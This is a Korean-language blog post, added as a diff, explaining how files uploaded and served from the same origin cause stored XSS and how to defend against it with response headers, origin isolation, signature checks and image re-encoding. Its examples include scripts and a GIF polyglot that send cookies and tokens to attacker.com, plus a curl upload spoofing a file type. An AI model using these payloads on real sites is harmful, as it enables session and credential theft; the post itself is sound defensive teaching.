@@ -1,0 +1,343 @@
+---
+date: "2026-07-30"
+title: "파일 업로드와 다운로드 보안 개념 정리"
+categories: ["Security", "HTTP", "Web"]
+summary: "업로드한 파일을 같은 오리진에서 내려줄 때 저장형 XSS 가 생기는 원리와 서버에서 막는 방법을 정리했습니다."
+thumbnail: "./thumbnail.png"
+---
+
+사용자가 업로드한 파일을 다시 내려받게 하는 기능은 흔하지만, 잘못 다루면 저장형 XSS(Stored XSS)로 이어진다. 이 문서는 그 원리를 브라우저 동작부터 서버 검증까지 계층별로 정리한다.
+
+---
+
+## 1. 문제의 뿌리: 브라우저는 URL을 기준으로 권한을 준다
+
+### 오리진(Origin)
+
+오리진은 `scheme + host + port`의 조합이며, 브라우저 보안의 기본 단위다.
+
+```
+https://example.com/upload/memo.html
+└─┬─┘  └────┬────┘
+scheme    host        → 오리진: https://example.com
+```
+
+브라우저는 "이 스크립트를 누가 작성했는가"가 아니라 **"어느 오리진에서 서빙되었는가"**를 보고 권한을 부여한다. URL이 전부다.
+
+### 같은 오리진에서 실행되면 벌어지는 일
+
+업로드된 `memo.html`이 서비스와 같은 오리진에서 서빙된다면, 그 안의 스크립트는 서비스가 직접 작성한 코드와 **완전히 동일한 권한**을 갖는다.
+
+```html
+<script>
+  // 1. 세션 쿠키 접근 (HttpOnly가 아니라면)
+  const cookie = document.cookie;
+
+  // 2. localStorage, sessionStorage 접근
+  const token = localStorage.getItem('accessToken');
+
+  // 3. 같은 오리진이므로 CORS 검사 없이, 세션 쿠키가 자동으로 붙은 채 API 호출
+  await fetch('/api/admin/users', { credentials: 'include' });
+
+  // 4. 탈취한 데이터 외부 전송
+  fetch('https://attacker.com/collect', {
+    method: 'POST',
+    body: JSON.stringify({ cookie, token }),
+  });
+</script>
+```
+
+관리자가 이 파일을 여는 순간, **관리자 권한으로 API를 호출하는 스크립트**가 돌아간다.
+
+### 다른 오리진이면 무해에 가깝다
+
+같은 파일이 별도 도메인에서 서빙되면 스크립트는 실행되더라도 할 수 있는 일이 거의 없다.
+
+```js
+document.cookie;                        // 그 도메인의 쿠키만 (비어 있음)
+localStorage.getItem('token');          // 별개의 저장소 (null)
+fetch('https://example.com/api/...');   // CORS 차단
+```
+
+GitHub이 사용자 콘텐츠를 `githubusercontent.com`에서, Google이 `googleusercontent.com`에서 서빙하는 이유가 이것이다. **업로드 파일의 오리진 분리는 가장 근본적인 격리 수단이다.**
+
+---
+
+## 2. 브라우저는 무엇을 보고 파일을 실행하는가
+
+파일 확장자가 아니라 **서버가 보낸 응답 헤더**가 기준이다.
+
+### 판정 순서
+
+```
+1. Content-Disposition: attachment 가 있는가?
+   → 있으면 무조건 다운로드. 여기서 끝.
+
+2. 없으면 Content-Type 확인
+   → text/html 이면 문서로 파싱하고 스크립트 실행
+
+3. X-Content-Type-Options: nosniff 가 없고 Content-Type이 애매하면
+   → 브라우저가 내용을 훑어보고 스스로 판단 (MIME 스니핑)
+```
+
+| 서버 응답 | 브라우저 동작 |
+| --- | --- |
+| `Content-Type: text/html` | 문서로 파싱, **스크립트 실행** |
+| `Content-Type: text/plain` | 소스가 텍스트로 표시됨 |
+| `Content-Type: application/octet-stream` | 다운로드 |
+| `Content-Disposition: attachment` | Content-Type과 무관하게 **다운로드** |
+
+### 중요한 감각: 실행이 기본값이다
+
+`Content-Type`은 누군가 의도적으로 지정하는 것이 아니라 **대부분 자동으로 붙는다.** nginx는 `mime.types`에서 확장자를 보고 매핑하고, S3는 업로드 시 저장된 메타데이터를 그대로 응답한다.
+
+```nginx
+# /etc/nginx/mime.types
+text/html    html htm shtml;
+image/jpeg   jpeg jpg;
+```
+
+즉 **"서버가 막지 않으면 실행된다."** 안 되게 하려면 별도 조치가 필요한 구조다.
+
+### MIME 스니핑
+
+`X-Content-Type-Options: nosniff`가 없으면 브라우저가 Content-Type을 무시하고 내용을 보고 판단할 수 있다. `.jpg`로 저장했어도 내용이 `<html>`로 시작하면 HTML로 렌더링해버린다. 확장자만 바꿔 저장하는 대응이 무력해지는 지점이다.
+
+### 여기서 말하는 "서버"
+
+화면(SPA 번들)을 내려주는 서버가 아니라, **그 파일 URL 요청을 받아 바이트를 응답하는 쪽**이다. 보통 셋 중 하나다.
+
+| URL 패턴 | 서빙 주체 | 조치 위치 |
+| --- | --- | --- |
+| `example.com/upload/...` | nginx, Apache 정적 서빙 | 웹서버 설정(location 블록) |
+| `example.com/api/file/download?id=...` | 백엔드 API 중계 | 백엔드 코드 |
+| `xxx.s3.region.amazonaws.com/...` | S3 직접 노출 | 업로드 시 메타데이터, 또는 CDN 헤더 정책 |
+
+개발자도구 Network 탭에서 다운로드 요청의 URL과 Response Headers(`Server:` 값 포함)를 보면 바로 확인된다.
+
+```bash
+curl -I "https://example.com/upload/memo.html"
+```
+
+---
+
+## 3. 프론트엔드가 할 수 있는 것: 네비게이션 회피
+
+### 새 탭으로 여는 방식
+
+```ts
+window.open(fileUrl, '_blank');
+// 또는
+<a href={fileUrl} target="_blank">다운로드</a>
+```
+
+새 탭이 그 URL로 **네비게이션**한다. 이후 동작은 위 2장의 판정 순서에 따라 브라우저가 결정한다. 서버가 막고 있지 않으면 렌더링된다. 새 탭이냐 현재 탭이냐는 무관하며, **네비게이션이라는 행위 자체**가 문제다.
+
+### 직접 다운로드
+
+```ts
+const a = document.createElement('a');
+a.href = fileUrl;
+a.download = fileName; // 이 속성이 핵심
+a.click();
+```
+
+`download` 속성이 있으면 브라우저는 네비게이션 대신 저장을 수행한다. 다만 **동일 오리진, 또는 CORS가 허용된 응답에서만 동작**한다. 파일 서버 도메인이 다르면 속성이 무시되고 새 탭 열림으로 폴백된다.
+
+도메인이 다르다면 Blob 경유가 확실하다.
+
+```ts
+const downloadFile = async (url: string, fileName: string) => {
+  const res = await fetch(url);
+  const blob = await res.blob();
+  const objectUrl = URL.createObjectURL(blob);
+
+  const a = document.createElement('a');
+  a.href = objectUrl;
+  a.download = fileName;
+  a.click();
+
+  URL.revokeObjectURL(objectUrl);
+};
+```
+
+파일 내용이 브라우저의 렌더링 컨텍스트를 거치지 않고 바로 디스크로 간다.
+
+### 프론트와 서버의 역할 구분
+
+`Content-Disposition`은 **프론트에서 붙일 수 없다.** 서버가 응답에 실어 보내는 응답 헤더이며, 브라우저는 받는 쪽이다.
+
+| 수단 | 담당 | 작동 방식 |
+| --- | --- | --- |
+| `download` 속성, Blob | 프론트 | **네비게이션을 일으키지 않음** |
+| `Content-Disposition: attachment` | 서버 | **네비게이션이 일어나도** 렌더링 대신 저장 |
+
+프론트는 문을 두드리지 않는 것이고, 서버는 문을 잠그는 것이다.
+
+### 프론트 조치의 한계
+
+프론트 수정은 **애플리케이션 화면을 통한 접근만** 차단한다. 파일 URL을 아는 사람이 주소창에 직접 입력하면 프론트 코드를 거치지 않으므로 그대로 실행된다. 유효한 완화책이지만 완전한 방어는 아니다.
+
+---
+
+## 4. 클라이언트 검증이 무력한 이유
+
+업로드 요청은 대략 이런 형태다.
+
+```http
+POST /api/upload HTTP/1.1
+Host: example.com
+Cookie: session=...
+Content-Type: multipart/form-data; boundary=----X
+
+------X
+Content-Disposition: form-data; name="file"; filename="memo.jpg"
+Content-Type: image/jpeg
+
+<script>fetch('https://attacker.com?c='+document.cookie)</script>
+------X--
+```
+
+`filename`과 `Content-Type`은 **클라이언트가 작성해서 보내는 문자열**이며, 실제 파일 내용과 아무 관계가 없다. 프록시 도구로 가로채 수정할 수 있고, 브라우저 없이 curl 한 줄로도 된다.
+
+```bash
+curl -X POST https://example.com/api/upload \
+  -H "Cookie: session=..." \
+  -F "file=@evil.html;type=image/jpeg;filename=memo.jpg"
+```
+
+`accept=".jpg,.png"`나 JS 확장자 검사는 **UX를 위한 장치이지 보안 통제가 아니다.** 브라우저에서 도는 코드는 전부 공격자가 통제하는 영역이다.
+
+---
+
+## 5. 서버 측 업로드 검증의 원리
+
+핵심 원칙은 하나다. **이름을 믿지 말고 내용을 봐라.**
+
+### 매직 넘버(파일 시그니처)
+
+거의 모든 파일 포맷은 맨 앞에 고정된 식별 바이트를 갖는다.
+
+| 포맷 | 시작 바이트(hex) | 의미 |
+| --- | --- | --- |
+| JPEG | `FF D8 FF` | — |
+| PNG | `89 50 4E 47 0D 0A 1A 0A` | `.PNG....` |
+| GIF | `47 49 46 38` | `GIF8` |
+| PDF | `25 50 44 46` | `%PDF` |
+| ZIP, xlsx, docx | `50 4B 03 04` | `PK..` |
+
+HTML은 시그니처가 없다. `<!DOCTYPE`나 `<html`로 시작하는 평범한 텍스트다. 따라서 **허용 목록의 시그니처와 일치하지 않으면 거부**하는 방식으로 자연히 걸러진다.
+
+```java
+byte[] header = new byte[8];
+inputStream.read(header);
+
+if (!matchesAny(header, ALLOWED_SIGNATURES)) {
+    throw new InvalidFileException("허용되지 않은 파일 형식");
+}
+```
+
+실무에서는 직접 구현하기보다 라이브러리를 쓴다. Java는 Apache Tika, Node는 `file-type` 등이 표준적이며, 내부 동작은 동일하다.
+
+### 매직 넘버만으로 부족한 이유
+
+**Polyglot 파일** — 두 포맷의 규칙을 동시에 만족하는 파일이다.
+
+```
+GIF89a/*
+<script>fetch('https://attacker.com?c='+document.cookie)</script>
+```
+
+앞 6바이트가 `GIF89a`라 시그니처 검사를 통과하지만, 브라우저가 HTML로 해석하면 스크립트가 실행된다. `/*`는 GIF 파서에게는 데이터, HTML에게는 주석 시작이라 양쪽 다 깨지지 않는다.
+
+**SVG**는 더 까다롭다. 정식 스펙에 `<script>` 태그가 포함되어 있어, 완벽하게 유효한 이미지이면서 스크립트가 동작한다. 시그니처 검사로는 잡을 수 없다.
+
+### 다층 방어
+
+**1. 확장자 화이트리스트(블랙리스트가 아니라)**
+
+```java
+// 블랙리스트 — 빠뜨린 것이 반드시 생긴다
+if (ext.equals("html") || ext.equals("php")) reject();
+// .htm, .shtml, .xhtml, .svg, .xml ... 끝이 없다
+
+// 화이트리스트
+if (!List.of("jpg", "jpeg", "png", "gif", "pdf").contains(ext)) reject();
+```
+
+**2. 파일명을 서버가 새로 생성**
+
+원본 파일명을 그대로 쓰지 않고 UUID 등으로 교체한다.
+
+```java
+String stored = UUID.randomUUID() + "." + validatedExt;
+// memo.jpg.html  →  3f2a...-9c1e.jpg
+```
+
+`memo.jpg.html` 같은 이중 확장자로 서버 설정을 속이는 공격과, `../../etc/passwd` 형태의 경로 조작(Path Traversal)이 함께 차단된다.
+
+**3. 저장 시 Content-Type을 서버가 결정**
+
+클라이언트가 보낸 Content-Type을 그대로 스토리지에 넘기면 조작된 값이 저장되고, 다운로드 시 그대로 응답된다. **검증된 확장자를 기준으로 서버가 다시 지정해야 한다.**
+
+```java
+// multipartFile.getContentType()  ← 클라이언트가 보낸 값. 쓰지 않는다
+// MIME_MAP.get(validatedExt)      ← 서버가 판단한 값
+```
+
+**4. 이미지 재인코딩**
+
+업로드된 이미지를 디코딩했다가 다시 인코딩해 저장한다.
+
+```java
+BufferedImage img = ImageIO.read(uploadedStream);  // 픽셀 데이터만 추출
+ImageIO.write(img, "jpg", outputStream);           // 완전히 새로 작성
+```
+
+픽셀 배열만 남기고 새 파일을 만들기 때문에 원본에 숨어 있던 것은 전부 소멸한다. Polyglot도, EXIF에 심어둔 페이로드도 남지 않는다. 이미지에 한해서는 가장 강력한 방어다. SVG는 벡터라 재인코딩이 불가능하므로, 아예 금지하거나 별도의 sanitize 라이브러리를 적용한다.
+
+### 검증 파이프라인
+
+```
+업로드 요청
+  ↓
+① 확장자 화이트리스트        ← 이름 기반 1차 필터
+  ↓
+② 매직 넘버 검증             ← 실제 바이트 확인
+  ↓
+③ 이미지면 재인코딩          ← 내용물 자체를 무해화
+  ↓
+④ 파일명 UUID로 재생성       ← 이중 확장자, 경로 조작 차단
+  ↓
+⑤ 서버가 Content-Type 지정   ← 조작된 메타데이터 차단
+  ↓
+저장
+```
+
+②까지가 최소선이고, ③이 있으면 사실상 안전하다.
+
+---
+
+## 6. 전체 방어 계층 요약
+
+| 계층 | 조치 | 담당 | 막는 것 |
+| --- | --- | --- | --- |
+| 업로드 차단 | 확장자 화이트리스트, 매직 넘버 검증, 이미지 재인코딩, 파일명 재생성 | 백엔드 | 악성 파일이 저장되는 것 자체 |
+| 응답 헤더 | `Content-Disposition: attachment`, `X-Content-Type-Options: nosniff` | 파일을 서빙하는 서버 | 저장된 파일이 브라우저에서 실행되는 것 |
+| 오리진 격리 | 업로드 파일을 별도 도메인에서 서빙 | 인프라 | 실행되더라도 세션, 스토리지, API 접근 |
+| 렌더링 회피 | `download` 속성, Blob 다운로드 | 프론트엔드 | 화면을 통한 네비게이션 |
+
+아래로 갈수록 값싸고 빠르게 적용할 수 있지만 범위가 좁고, 위로 갈수록 근본적이다. 프론트 조치는 유효한 완화책이지만 URL 직접 접근 경로를 막지 못하므로, 서버 측 대응과 함께 가야 한다.
+
+---
+
+## 부록: 현황 진단 체크리스트
+
+1. 개발자도구 Network 탭에서 다운로드 요청의 **URL 패턴** 확인 → 서빙 주체 파악
+2. 해당 응답의 **Response Headers** 확인
+   - `Content-Disposition: attachment` 존재 여부
+   - `Content-Type` 값
+   - `X-Content-Type-Options: nosniff` 존재 여부
+   - `Server` 값 (nginx, AmazonS3 등)
+3. 업로드 파일의 도메인이 서비스 도메인과 **분리되어 있는지**
+4. 프론트 검증을 우회한 확장자(`.html`, `.svg` 등)가 실제로 저장 가능한지
